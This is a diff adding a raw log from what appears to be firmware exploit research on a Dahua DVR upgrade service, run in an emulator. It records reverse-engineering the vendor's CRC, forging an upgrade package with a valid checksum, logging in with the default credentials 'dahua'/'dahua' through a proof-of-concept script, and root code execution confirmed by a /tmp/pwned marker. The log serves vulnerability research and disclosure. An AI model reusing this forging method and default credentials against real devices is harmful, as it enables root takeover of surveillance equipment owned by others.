@@ -1,0 +1,40 @@
+  "payload_crc32_computed": 1407581509,
+  "payload_crc32_matches": false
+}
+0x000003bc    6503088 /mnt/dom_bin/bzImage sha256=8a0b64a9d6867348e7fbcc6caedb84744d77e1d4a3b3052a383253d3b6b2a5c2
+0x00633e6c   94034248 /mnt/dom_bin/svr_image.gz sha256=f72111aabe49a8fb0d631eb81b41305ed45291475aef9cf358d18d04ac35f998
+rootfs.img: 268435456 bytes sha256=6868b446e115152fe9a18ec4b0cf60af855cce10c2091d19b14edd61195995b2
+0bf90f6bcd50658b74166499d469117961d8aca25fe60b70ddb9926c928cb40c  _work/x/upgraded
+header CRC field      : 0x5590d2c4
+vendor loop (recomputed) over [0x3BC,100538597): 0x5590d2c4  match=True
+zlib.crc32 of same range (standard CRC-32)         : 0x53e5fd45  match=False
+item[0] type=kernel offset=0x3bc size=6503088 path=/mnt/dom_bin/bzImage
+item[1] type=rootfs offset=0x633e6c size=94034248 path=/mnt/dom_bin/svr_image.gz
+need_check_script=1 script@0x5fe17b4+305 -> /tmp/extended_script.sh
+wrote _work/poc_forged.bin: 6504403 bytes, CRC field 0x5b389718, recomputed 0x5b389718, stale=no
+  item[0] type=kernel offset=0x3bc size=6503088 path=/mnt/dom_bin/bzImage
+  item[1] type=bin offset=0x633e6c size=57 path=/tmp/poc_item_write
+wrote _work/poc_stale_crc.bin: 6504403 bytes, CRC field 0x5590d2c4, recomputed 0x5b389718, stale=YES (negative control)
+  item[0] type=kernel offset=0x3bc size=6503088 path=/mnt/dom_bin/bzImage
+  item[1] type=bin offset=0x633e6c size=57 path=/tmp/poc_item_write
+debugfs 1.47.2 (1-Jan-2025)
+-rw-r--r-- 1 tangzhizhuo users 537919488 Dec 29 03:25 dom.raw
+drwxr-xr-x 2 tangzhizhuo users         2 Dec 29 03:25 dom_bin
+-rw-r--r-- 1 tangzhizhuo users 100690322 Dec 29 03:25 poc.gz
+-rw-r--r-- 1 tangzhizhuo users  94034248 Dec 29 03:25 svr_image.gz
+{"port": 51805, "packages": [{"label": "stale", "path": "_work/poc_stale_crc.bin", "bytes": 6504403, "sent": true}], "accel": "kvm", "poc_done": false, "qemu_exit": 0}
+{"port": 45547, "packages": [{"label": "forged", "path": "_work/poc_forged.bin", "bytes": 6504403, "sent": true}], "accel": "kvm", "poc_done": true, "qemu_exit": 0}
+--- python3 poc/emu/poc_3800.py 127.0.0.1 34923 _work/poc_forged.bin
+[login user=b'dahua' password=b'dahua'] reply b000000000000000000000000500000000000000000000000000000000000000 -> LOGIN SUCCESS
+[start total=6504403] reply ba00000000000000007374617274000000000000000000000100000000000000 -> START ACK
+[data] sent 6504403 bytes in 0.1s
+[end] tag 'End' sent
+--- guest evidence (runC)
+[mUPGRADED_MSG: Login success!
+[m[0;32;32m[LIBDVR] script support ungrade
+[mOpen file:/tmp/poc_item_write type:bin OK
+=== 32.13 107.34 MARKER /tmp/pwned FOUND ===
+B02-26 POC: package script executed as uid=0 euid=0 argv0=/tmp/extended_script.sh
+echo "B02-26 POC: package script executed as uid=$(id -u) euid=$(id -u) argv0=$0" > /tmp/pwned
+echo "B02-26 POC: package script executed as uid=$(id -u)" > /dev/console
+VMs left: 0
